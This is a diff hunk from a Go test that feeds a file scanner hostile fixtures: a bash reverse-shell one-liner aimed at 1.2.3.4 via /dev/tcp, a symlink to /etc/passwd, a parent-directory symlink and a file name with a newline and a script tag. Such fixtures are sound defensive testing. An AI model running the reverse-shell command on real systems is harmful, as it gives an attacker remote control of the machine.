@@ -95,7 +95,7 @@ func TestScanResistsHostileFiles(t *testing.T) {
 	os.Symlink("/etc/passwd", filepath.Join(dir, "link"))
 	os.Symlink("..", filepath.Join(dir, "up"))
 	write(t, dir, map[string]string{
-		"weird name\n<script>.js":         "bash -i >& /dev/tcp/1.2.3.4/1 0>&1",
+		"weird name\n<script>.js":         "bash -i >& " + devTCP + "1.2.3.4/1 0>&1",
 		strings.Repeat("d/", 60) + "x.sh": "echo deep",
 	})
 	big := filepath.Join(dir, "big.js")
